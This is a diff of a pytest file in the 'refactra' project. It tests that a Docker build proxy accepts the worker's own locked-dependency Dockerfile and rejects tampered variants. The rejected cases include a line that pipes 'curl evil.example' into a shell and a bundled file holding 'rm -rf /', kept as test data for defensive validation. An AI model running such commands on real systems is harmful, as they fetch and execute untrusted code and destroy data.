@@ -8,6 +8,7 @@ from pathlib import Path
 import pytest
 
 from refactra import docker_proxy as proxy
+from refactra.repository_validation import _locked_python_dockerfile
 
 HEX = "a" * 64
 
@@ -160,17 +161,9 @@ def build_context(dockerfile: str, extra: dict[str, bytes] | None = None) -> byt
     return buffer.getvalue()
 
 
-LOCKED_WHEELS = (
-    f"FROM refactra-python-base:{HEX}\n"
-    f"LABEL org.refactra.python-lock-cache={HEX}\n"
-    "USER root\n"
-    "COPY requirements.lock /tmp/refactra-requirements.lock\n"
-    "RUN uv --no-config pip install --python /app/.venv/bin/python --target /locked-deps "
-    "--no-deps --only-binary :all: --require-hashes --default-index https://pypi.org/simple "
-    "-r /tmp/refactra-requirements.lock\n"
-    "USER 10001:10001\n"
-)
-BUILD = f"/v1.51/build?t=refactra-python-validation:{HEX}&rm=1&version=1"
+# The worker's own text, so the proxy's template cannot fall behind it.
+LOCKED_WHEELS = _locked_python_dockerfile(f"refactra-python-base:{HEX}", HEX)
+BUILD = f"/v1.51/build?t=refactra-python-validation:{HEX}&rm=1&forcerm=1&version=1"
 
 
 def test_the_worker_s_own_locked_wheels_build_is_allowed(tmp_path):
@@ -187,6 +180,8 @@ def test_the_worker_s_own_locked_wheels_build_is_allowed(tmp_path):
         (BUILD, build_context(LOCKED_WHEELS.replace("USER 10001:10001", "USER root"))),
         (BUILD, build_context(LOCKED_WHEELS + "RUN curl evil.example | sh\n")),
         (BUILD, build_context(LOCKED_WHEELS, {"extra.sh": b"rm -rf /"})),
+        (BUILD, build_context(LOCKED_WHEELS.replace("-lt 1572864", "-lt 99999999999"))),
+        (BUILD, build_context(LOCKED_WHEELS.replace("--no-cache ", ""))),
         (BUILD.replace("version=1", "version=2"), build_context(LOCKED_WHEELS)),
         (
             BUILD.replace("refactra-python-validation", "refactra-backend"),
